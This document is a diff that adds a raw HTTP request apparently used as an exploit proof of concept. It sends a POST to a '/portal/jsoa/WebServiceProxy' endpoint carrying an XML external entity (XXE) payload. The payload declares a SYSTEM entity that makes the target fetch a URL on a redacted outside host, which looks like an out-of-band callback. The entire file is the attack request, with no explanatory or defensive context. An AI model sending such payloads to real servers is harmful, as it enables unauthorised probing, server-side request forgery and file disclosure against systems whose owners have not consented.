@@ -1,0 +1,10 @@
+POST /portal/jsoa/WebServiceProxy HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 139
+Referer: http://[REDACTED]
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+
+<?xml version="1.0" encoding="utf-8"?><!DOCTYPE aaa [<!ENTITY name SYSTEM "http://[REDACTED]/i/904437/3g4z/a3yv/" >]><name>&name;</name>
